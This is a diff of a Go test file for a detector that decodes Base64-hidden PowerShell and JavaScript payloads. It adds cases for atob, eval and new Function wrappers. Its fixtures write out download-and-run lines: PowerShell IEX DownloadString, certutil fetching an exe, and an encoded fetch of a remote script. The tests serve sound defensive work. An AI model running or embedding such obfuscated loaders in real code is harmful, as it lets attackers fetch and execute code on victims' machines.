@@ -169,6 +169,7 @@ func TestDecoded(t *testing.T) {
 	inner := `IEX (New-Object Net.WebClient).DownloadString('http://10.0.0.1/a.ps1')`
 	enc := encodeCommand(inner)
 	literal := base64.StdEncoding.EncodeToString([]byte("certutil -urlcache -f http://10.0.0.2/b.exe b.exe"))
+	script := base64.StdEncoding.EncodeToString([]byte("fetch('https://203.0.113.9/c.js')"))
 	binary := base64.StdEncoding.EncodeToString([]byte{0x4d, 0x5a, 0x90, 0, 3, 0, 0, 0, 4, 0, 0, 0, 0xff, 0xff, 0, 0, 0xb8, 0, 0, 0})
 	tests := []struct {
 		name string
@@ -181,6 +182,11 @@ func TestDecoded(t *testing.T) {
 		{"-ec without padding", "powershell -ec " + strings.TrimRight(enc, "="), []Payload{{inner, PowerShell}}},
 		{"a literal that is text", `$s = [Convert]::FromBase64String("` + literal + `")`, []Payload{{"certutil -urlcache -f http://10.0.0.2/b.exe b.exe", ""}}},
 		{"a literal that is a binary", `[Convert]::FromBase64String("` + binary + `")`, nil},
+		{"atob of code", `new Function(atob("` + script + `"))();`, []Payload{{"fetch('https://203.0.113.9/c.js')", ""}}},
+		{"atob in a template literal", "eval(atob(`" + script + "`))", []Payload{{"fetch('https://203.0.113.9/c.js')", ""}}},
+		{"atob of a binary", `new Function(atob('` + binary + `'))();`, nil},
+		{"atob of a value", `const claims = JSON.parse(atob(token.split(".")[1]));`, nil},
+		{"atob of a short value", `atob("aGVsbG8=")`, nil},
 		{"-ExecutionPolicy is not -EncodedCommand", "powershell -ExecutionPolicy " + enc, nil},
 		{"-e with text that is not Base64 text", "grep -e AAAAAAAAAAAAAAAAAAAAAAAA file", nil},
 		{"not Base64 at all", "powershell -enc !!!!", nil},
